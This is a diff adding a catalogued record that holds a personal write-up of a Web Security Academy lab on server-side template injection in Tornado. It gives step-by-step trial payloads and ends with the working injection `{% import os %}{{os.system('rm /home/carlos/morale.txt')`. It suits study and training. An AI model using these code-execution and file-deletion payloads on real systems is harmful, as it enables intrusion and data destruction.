@@ -1,0 +1,18 @@
+id: wsa/ssti/lab-02.md
+title: 'Lab: Basic server-side template injection (code context)'
+category: Payloads
+tool: null
+vuln_class: Ssti
+tags:
+- wsa
+- ssti
+source_repo: Web-Security-Academy-Series
+source_path: ssti/lab-02.md
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/ssti/lab-02.md
+source_license: GPL-3.0-or-later
+upstream_hash: 2f139cb364b3d17442d289a34709e1aa38fe9a2bef261a5509ee3ad649e17a52
+ingest_hash: 9c5b5153f88ee18b4ea26abf4eed1824129f4a966675581099bb7d61d59f0849
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# Lab: Basic server-side template injection (code context)\n\nThis lab is vulnerable to server-side template injection due to the way it unsafely uses a Tornado template. To solve the lab, review the [Tornado documentation](https://www.tornadoweb.org/en/stable/index.html) to discover how to execute arbitrary code, then delete the morale.txt file from Carlos's home directory.\n[Tornado Docs on OS Commands](https://www.tornadoweb.org/en/stable/template.html)\n\n>You can log in to your own account using the following credentials: wiener:peter\n\nThe injectable field is in the email and name change field/functionality\n\n**Request**\n```HTTP\nPOST /my-account/change-blog-post-author-display\n```\n\n**Response:**\n`blog-post-author-display=user.nickname`\n\nThe users nick name is displayed in comment section\n\n**Tried this:**\n`blog-post-author-display={{user.nickname}}`\nDisplays nickname in comment section with squirley braces around it\n\nblog-post-author-display=user.nickname}}{{2*2}}\nDisplays this:\n`H0td0g4}}`\n\nSo u can break out of the template and force it to do maths\nnow force it to do os commands\n\nGetting the syntax correct on the exploit was the most difficult part\nI knew what to do though\nIt was the correct number of squirley braces to use, in conjunction with the ones already \nat play on the back end\n\nThis caused a syntax error, but got me closer\n`blog-post-author-display=user.nickname}}{{% system.os(\"ls\") %}}`\n\nAccording to the documentation, just need one `{` around the import, and then double `{{ }}`\naround the commands/code\n\n`{% import os %} {{os.system('ls')`\n\nThis syntax worked\n`blog-post-author-display=user.nickname}}{% import os %}{{os.system('ls')`\nresulted in\nmorale.txt H0td0g0\n\nTherefore, now rm morales.txt\n`blog-post-author-display=user.nickname}}{% import os %}{{os.system('rm morale.txt')`\n\n### The Correct Syntax\n```python\n{% import os %}{{os.system('ls')\n```\n\n```\n=user.nickname}}{% import os %}{{os.system('ls')`\n```\nSuccessfully executed the `ls` command\n\nThe  full path of the system command / exploit\n`blog-post-author-display=user.nickname}}{% import os %}{{os.system('rm /home/carlos/morale.txt')`\n\n```\n=user.nickname}}{% import os %}{{os.system('rm\n/home/carlos/morale.txt')`\n```\n\nAnd so, the exact syntax of the payload:\n```python\n{% import os %}{{os.system('rm /home/carlos/morale.txt')\n```"
